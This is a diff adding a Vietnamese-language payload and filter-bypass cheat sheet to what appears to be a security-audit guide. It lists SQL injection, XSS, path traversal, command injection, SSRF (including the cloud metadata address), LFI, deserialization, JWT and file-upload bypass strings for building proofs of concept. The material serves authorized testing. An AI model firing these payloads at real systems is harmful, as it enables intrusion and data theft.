@@ -118,3 +118,29 @@ rg -n -e "DEBUG\s*=\s*True|app\.run\(.*debug=True|CORS\(.*\*|Access-Control-Allo
 rg -n -e "0\.0\.0\.0|ALLOWED_HOSTS\s*=\s*\[\s*'\*'"
 ```
 Dùng kèm: quét file `.env`, `config`, lịch sử build, Dockerfile, CI yaml.
+
+---
+
+## Payload/bypass theo lớp (để dựng PoC & kiểm tra qua filter)
+
+Dùng khi đánh giá "control trên path có bị vượt không" và khi viết PoC. Chọn
+payload hợp ngữ cảnh, đừng rải bừa.
+
+- **SQLi**: `' OR 1=1-- -`, `" OR "1"="1`, UNION-based, boolean/time-blind
+  (`' AND SLEEP(5)-- -`), bypass lọc bằng comment `/**/`, case `SeLeCt`, encode.
+- **XSS**: `<script>`, `"><img src=x onerror=alert(1)>`, `javascript:`, event
+  handler, bypass qua thuộc tính/`svg`/`<` encode, DOM sink (`innerHTML`).
+- **Path traversal**: `../`, `..%2f`, `..%252f` (double-encode), `....//`,
+  null byte `%00`, absolute path, symlink.
+- **Command injection**: `;`, `|`, `&&`, `$(...)`, backtick, newline `%0a`,
+  `${IFS}` thay space.
+- **SSRF**: `http://127.0.0.1`, `http://169.254.169.254/` (metadata),
+  `http://[::1]`, decimal/octal IP, redirect về internal, DNS rebinding.
+- **LFI/RFI**: `/etc/passwd`, `php://filter/convert.base64-encode/resource=`,
+  `data://`, log poisoning.
+- **Deserialize**: ysoserial (Java), pickle `__reduce__` (Python),
+  `node-serialize` IIFE (Node).
+- **Auth/JWT**: `alg:none`, ký lại bằng key yếu/public key, `kid` injection,
+  token không hết hạn, trùng lặp claim.
+- **Upload**: đổi đuôi kép `.php.jpg`, magic byte giả, `.htaccess`,
+  content-type spoof, SVG chứa script.
